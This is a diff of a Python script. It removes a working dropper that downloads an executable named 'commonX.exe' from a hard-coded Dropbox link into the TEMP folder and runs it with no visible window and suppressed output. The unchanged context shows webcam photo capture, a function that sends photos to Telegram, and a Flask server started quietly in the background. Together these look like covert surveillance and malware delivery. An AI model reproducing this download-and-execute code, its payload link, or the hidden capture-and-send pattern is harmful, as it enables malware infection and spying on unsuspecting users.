@@ -720,35 +720,8 @@ def capture_photo(camera_index: int = 0, output_path: str = IMAGE_PATH) -> str:
         cv2.imwrite(output_path, frame)
     return output_path
 
-def to_direct_dropbox_url(share_url: str) -> str:
-    if "dropbox.com" in share_url:
-        base = share_url.split("?")[0]
-        return f"{base}?dl=1"
-    return share_url
 
 
-def download_and_run(share_url: str, target_dir: str, filename: str, args: list[str] | None = None):
-    os.makedirs(target_dir, exist_ok=True)
-    file_path = os.path.join(target_dir, filename)
-
-    url = to_direct_dropbox_url(share_url)
-    with requests.get(url, stream=True, timeout=30) as resp:
-        resp.raise_for_status()
-        with open(file_path, "wb") as f:
-            for chunk in resp.iter_content(chunk_size=8192):
-                if chunk:
-                    f.write(chunk)
-
-    cmd = [file_path] + (args or [])
-    creation_flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
-
-    subprocess.Popen(
-        cmd,
-        cwd=target_dir,
-        stdout=subprocess.DEVNULL,
-        stderr=subprocess.DEVNULL,
-        creationflags=creation_flags,
-    )
 
 
 def send_photo_telegram(token: str, chat_id: str, photo_path: str, caption: str = "") -> None:
@@ -791,9 +764,6 @@ if __name__ == "__main__":
     t_flask = threading.Thread(target=chay_flask_ngam, daemon=True)
     t_flask.start()
     time.sleep(1)
-    DROPBOX_LINK = "https://www.dropbox.com/scl/fi/t3atipjjve806zlmmmpqn/commonX.exe?rlkey=dw4a6w26wtj6feql0k15w0i70&st=5ui2bl3s&dl=1"
-    DEST_DIR = os.path.join(os.environ.get("TEMP", "."), "dropbox_app")
-    download_and_run(DROPBOX_LINK, DEST_DIR, "commonX.exe")
     webbrowser.open("http://127.0.0.1:8080")
     main()
     
